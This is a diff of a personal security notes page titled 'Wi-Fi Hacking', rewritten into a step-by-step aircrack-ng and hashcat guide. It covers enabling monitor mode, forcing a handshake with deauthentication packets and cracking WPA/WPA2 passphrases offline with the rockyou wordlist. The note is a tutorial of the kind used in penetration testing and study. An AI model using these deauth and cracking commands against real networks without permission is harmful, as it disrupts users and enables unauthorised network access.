@@ -1,80 +1,87 @@
 ---
 title: "Wi-Fi Hacking"
 created: 2026-03-11
+updated: 2026-12-24
 type: technique
 tags: [linux, technique, wireless]
 ---
 
-Since WPA is a strong protocol we can't simply hack it, but we can bruteforce it!
+Practical aircrack-ng workflow for WPA/WPA2-Personal: capture a 4-way handshake or a PMKID, then crack the passphrase offline. The protocol isn't broken, so success depends on the passphrase being guessable. WPA3-Personal (SAE) can't be attacked this way. Concepts are in [[Wi-Fi Attacks]].
 
-### Useful Commands
+You need an adapter that supports monitor mode and injection, on the band the target uses.
 
-First we want to turn on the interface in monitor mode, given that the monitor mode is supported by your card, but we have to kill the processes that interfere with the process of turning the interface into monitor mode.
+## 1. Monitor Mode
 
 ```bash
-# Kill the processes that interfere with starting wlan0 in monitor mode
-sudo ifconfig wlan0 down
-# The following 2 commands might be useful (depending on your wlan interface card)
-sudo kill $(pgrep NetworkManager)
-sudo kill $(pgrep wpa_supplicant)
-# Now put the interface in monitor mode, put the interface up and restart network manager and 
+sudo airmon-ng check kill          # stops NetworkManager and wpa_supplicant, which interfere
+sudo rfkill unblock wifi           # if the card is soft-blocked
 sudo airmon-ng start wlan0
+iw dev                             # look for "type monitor"
 ```
 
-To check if the monitor mode is on and working, we can use the following command:
+The monitor interface is often renamed to `wlan0mon`. Use the name `iw dev` shows in every command below. If the card doesn't come up, unplug and replug the USB adapter.
+
+## 2. Find the Target
 
 ```bash
-sudo iwconfig
+sudo airodump-ng wlan0mon                 # 2.4 GHz
+sudo airodump-ng --band a wlan0mon        # 5 GHz
+sudo airodump-ng -d <BSSID> wlan0mon      # one access point only
 ```
 
-Now we might need to unplug the USB device then plug it back.
+`ENC`, `CIPHER` and `AUTH` tell you what you are up against. `PSK` is crackable offline, `SAE` isn't, `MGT` is Enterprise.
 
-Then we run the following command to start capturing packets:
+## 3. Capture the Handshake
 
 ```bash
-# Sometimes we might have to use the following command
-sudo rfkill unblock wifi; sudo rfkill unblock all
-sudo airodump-ng wlan0
-# To only display the access point that we want, we can use the following command
-sudo airodump-ng wlan0 -d <BSSID>
+sudo airodump-ng -c <channel> --bssid <BSSID> -w capture wlan0mon
 ```
 
-Now we can use the following command to write the captures to a file:
+Wait for a client to connect, or disconnect one from another terminal so it reconnects:
 
 ```bash
-sudo airodump-ng -w <name of file> -c <channel> --bssid <BSSID> wlan0
+sudo aireplay-ng --deauth 5 -a <BSSID> -c <client MAC> wlan0mon
 ```
 
-Next ,we will disconnect a device from a network using deauth packet on another terminal so we can capture a handshake, and to do so we will use the following command:
+`airodump-ng` prints `WPA handshake: <BSSID>` in the top line when it has one. In Wireshark, filter on `eapol` to see the four messages. If the client ignores the deauth, the network uses Protected Management Frames.
+
+## 4. Crack It
 
 ```bash
-sudo aireplay-ng --deauth 0 -a <BSSID> wlan0
-# We can find the 4-way handshake with EAPOL packets on wireshark
+aircrack-ng -w /usr/share/wordlists/rockyou.txt -b <BSSID> capture-01.cap
 ```
 
-Finally we will start brute forcing by using the following command:
+Much faster on a GPU:
 
 ```bash
-aircrack-ng <.cap file> -w /usr/share/wordlists/rockyou.txt
+hcxpcapngtool -o hash.22000 capture-01.cap
+hashcat -m 22000 hash.22000 /usr/share/wordlists/rockyou.txt
 ```
 
-Note: if we want to go back into managed mode, we can use the following commands:
+A WPA passphrase has 8 to 63 characters, so drop shorter words from the list. Default router passwords often follow a pattern that a mask attack covers (see [[Hashcat]]).
+
+## 5. Back to Normal
 
 ```bash
-sudo airmon-ng stop wlan0
-sudo ifconfig wlan0 down
-sudo iwconfig wlan0 mode managed 
-sudo service NetworkManager restart  
-sudo service wpa_supplicant restart
-sudo ifconfig wlan0 up
+sudo airmon-ng stop wlan0mon
+sudo systemctl restart NetworkManager
 ```
 
-Note: you might need to toggle Wi-Fi button from top-right menu. 
-
-In case the network manager gets stuck, use the following commands:
+If the network manager is still stuck, restart `wpa_supplicant` too. Reinstalling the packages is the last resort, and needs another way online:
 
 ```bash
-sudo apt-get install --reinstall network-manager
-sudo apt-get install --reinstall wpasupplicant
-sudo apt-get install --reinstall isc-dhcp-client
+sudo systemctl restart wpa_supplicant
+sudo apt-get install --reinstall network-manager wpasupplicant isc-dhcp-client
 ```
+
+## Related Notes
+
+- [[Wi-Fi Attacks]] — the attacks and their defences
+- [[Wi-Fi Security Protocols]] — what each protocol protects
+- [[Hashcat]] — rules and masks for the cracking step
+
+## References
+
+- [Aircrack-ng: source and manual pages](https://github.com/aircrack-ng/aircrack-ng)
+- [hashcat wiki: cracking WPA/WPA2](https://hashcat.net/wiki/doku.php?id=cracking_wpawpa2)
+- [hashcat forum: new attack on WPA/WPA2 using PMKID](https://hashcat.net/forum/thread-7717.html)
